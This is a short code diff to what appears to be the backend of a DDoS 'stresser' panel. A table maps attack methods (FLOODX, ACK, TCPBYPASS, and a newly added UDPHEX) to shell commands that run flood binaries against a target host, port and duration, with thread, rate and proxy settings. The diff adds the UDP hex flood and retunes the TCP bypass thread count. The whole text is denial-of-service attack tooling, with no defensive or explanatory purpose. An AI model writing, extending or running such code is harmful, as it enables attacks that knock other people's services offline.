@@ -25,6 +25,7 @@ const methods = {
   FLOODX: 'floodx.js',
   ACK: 'ack',
   TCPBYPASS: 'tcp',
+  UDPHEX: 'hex',
 };
 
 // pid -> { child, method, host, startedAt }
@@ -47,7 +48,8 @@ function generateCommand(method, host, time, port) {
     case 'FLH':       return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'PRIVZ':     return `./priv-z -target ${host} -time ${time} -rate 10000 -threads 512`;
     case 'ACK':       return `./ack ${host} ${port} ${time} 4`;
-    case 'TCPBYPASS': return `./tcp ${host} ${port} ${time} 64`;
+    case 'TCPBYPASS': return `./tcp ${host} ${port} ${time} 32`;
+    case 'UDPHEX':    return `./hex ${host} ${port} ${time} 6`;
     default:          return null;
   }
 }
